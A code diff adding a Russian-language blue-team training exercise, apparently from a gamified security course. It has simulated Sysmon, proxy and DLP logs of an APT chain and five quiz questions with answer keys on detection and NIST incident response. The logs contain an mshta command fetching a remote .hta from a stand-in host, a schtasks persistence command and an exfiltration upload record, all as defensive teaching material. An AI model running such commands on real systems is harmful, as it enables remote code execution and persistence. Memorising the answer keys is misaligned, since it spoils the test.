@@ -836,9 +836,93 @@ ServiceName: MSSQLSvc/db01.corp.local:1433 | TicketEncryptionType: 0x17 (RC4-HMA
     track: 'blue',
     bossChallenge: {
       title: 'БОСС-РЕЙД СЕКТОРА 4 (Blue Team): Сдерживание APT-инцидента',
-      scenario: 'Расследование и сдерживание комплексной APT-атаки на корпоративную инфраструктуру с составлением отчёта по NIST SP 800-61.',
-      logs: '',
-      questions: [],
+      scenario: 'Расследование и сдерживание комплексной APT-цепочки (фишинговый документ → C2-маяк → горизонтальное перемещение → эксфильтрация) с составлением отчёта IR по NIST SP 800-61.',
+      logs: `[2026-12-25 09:12:04] Sysmon EventID 1 (WS-FIN-08):
+ParentImage: C:\\Program Files\\Microsoft Office\\EXCEL.EXE
+Image: C:\\Windows\\System32\\mshta.exe
+CommandLine: mshta https://cdn-fin-sync.example/invoice_q4.hta
+User: CORP\\m.sokolova
+
+[2026-12-25 09:14:30] Proxy/Firewall Log (WS-FIN-08 -> External):
+src=10.30.12.18 dst=198.51.100.91 dst_host=cdn-fin-sync.example port=443 reqs=180 avg_interval=60.1s bytes_std=14 [C2 Beaconing pattern]
+
+[2026-12-25 09:28:11] Security EventID 4624 (FS-CORP-02):
+LogonType: 3 (Network) | AuthPackage: NTLM | SourceIP: 10.30.12.18
+AccountName: svc_backup_fin | ElevatedToken: Yes [Lateral Movement via SMB]
+
+[2026-12-25 09:33:45] Sysmon EventID 1 (FS-CORP-02):
+Image: C:\\Windows\\System32\\schtasks.exe
+CommandLine: schtasks /create /tn "\\Microsoft\\Windows\\Update\\SyncCheck" /tr "C:\\Users\\Public\\sync_agent.exe" /sc hourly
+
+[2026-12-25 09:41:20] Proxy/DLP Alert (FS-CORP-02 -> External):
+src=10.30.100.25 dst=198.51.100.91 dst_host=cdn-fin-sync.example method=PUT bytes_out=412800000 file=finance_q4_archive.7z`,
+      questions: [
+        {
+          id: 'boss4_q1',
+          question: 'Какая точка первичного проникновения (Initial Access / Execution) зафиксирована в 09:12:04 на рабочей станции WS-FIN-08?',
+          options: [
+            'SQL-инъекция на публичном сайте',
+            'Фишинговый документ Excel, породивший LOLBin mshta.exe для загрузки удалённого invoice_q4.hta (MITRE T1218.005)',
+            'Перебор пароля SSH на Linux-шлюзе',
+            'Подмена DNS-записи на контроллере домена'
+          ],
+          correctIndex: 1,
+          explanation: 'Sysmon Event ID 1 показывает нетипичное дерево процессов `EXCEL.EXE -> mshta.exe` с загрузкой удалённого `.hta`-скрипта.',
+          topicTags: ['sysmon', 'initial-access', 'lolbins']
+        },
+        {
+          id: 'boss4_q2',
+          question: 'Какой признак в логах прокси в 09:14:30 подтверждает наличие активного C2-маяка (Beaconing) к 198.51.100.91?',
+          options: [
+            '180 запросов с ровным интервалом 60.1 с и минимальным разбросом размера (bytes_std=14) к домену cdn-fin-sync.example',
+            'Однократная загрузка файла размером 10 МБ',
+            'Использование порта 443 само по себе',
+            'Обращение рабочей станции к внутреннему DNS'
+          ],
+          correctIndex: 0,
+          explanation: 'Строгая периодичность (~60 с) и почти постоянный размер ответов от редкого внешнего домена — классический паттерн C2-маяка.',
+          topicTags: ['threat-hunting', 'beaconing', 'c2']
+        },
+        {
+          id: 'boss4_q3',
+          question: 'Какой механизм закрепления (Persistence) создал злоумышленник на файловом сервере FS-CORP-02 в 09:33:45?',
+          options: [
+            'Новое задание cron в /etc/crontab',
+            'Задачу планировщика Windows (Scheduled Task "\\Microsoft\\Windows\\Update\\SyncCheck"), ежечасно запускающую C:\\Users\\Public\\sync_agent.exe',
+            'Правило CORS на веб-сервере',
+            'Новый Docker-контейнер'
+          ],
+          correctIndex: 1,
+          explanation: 'Команда `schtasks /create` создала замаскированную задачу планировщика для регулярного запуска импланта из `C:\\Users\\Public\\`.',
+          topicTags: ['persistence', 'scheduled-tasks', 'dfir']
+        },
+        {
+          id: 'boss4_q4',
+          question: 'Какой порядок действий на фазе Containment (NIST SP 800-61 / RFC 3227) оптимален для WS-FIN-08 и FS-CORP-02?',
+          options: [
+            'Жёстко выключить оба сервера из розетки и сразу отформатировать диски',
+            'Сетевая изоляция обоих хостов через EDR (сохранив RAM), блокировка 198.51.100.91 и cdn-fin-sync.example на периметре, отзыв сессий m.sokolova и svc_backup_fin',
+            'Написать письмо пользователю m.sokolova и подождать ответа до завтра',
+            'Отключить Sysmon и прокси-логи, чтобы снизить нагрузку'
+          ],
+          correctIndex: 1,
+          explanation: 'EDR-изоляция останавливает эксфильтрацию и C2 без потери летучих улик в ОЗУ, а блокировка C2 и отзыв скомпрометированных УЗ пресекают дальнейшее движение.',
+          topicTags: ['nist-800-61', 'containment', 'rfc-3227']
+        },
+        {
+          id: 'boss4_q5',
+          question: 'Какие меры Eradication и долгосрочного харденинга закроют повторение этой APT-цепочки?',
+          options: [
+            'Удалить задачу SyncCheck и sync_agent.exe, пересобрать хосты, провести ротацию паролей, внедрить Sigma-правило на Office -> LOLBins, сегментацию (Default Deny SMB) и запрет NTLM/избыточных прав svc_backup_fin',
+            'Ограничиться блокировкой одного SHA-256 хэша файла invoice_q4.hta',
+            'Переименовать сервер FS-CORP-02',
+            'Увеличить размер диска прокси-сервера'
+          ],
+          correctIndex: 0,
+          explanation: 'Зрелое закрытие инцидента сочетает полную зачистку персистентности, поведенческий Sigma-детект (TTP) и архитектурный харденинг (микросегментация + наименьшие привилегии).',
+          topicTags: ['eradication', 'sigma', 'zero-trust']
+        }
+      ],
       requiredReport: true
     },
     nodes: []
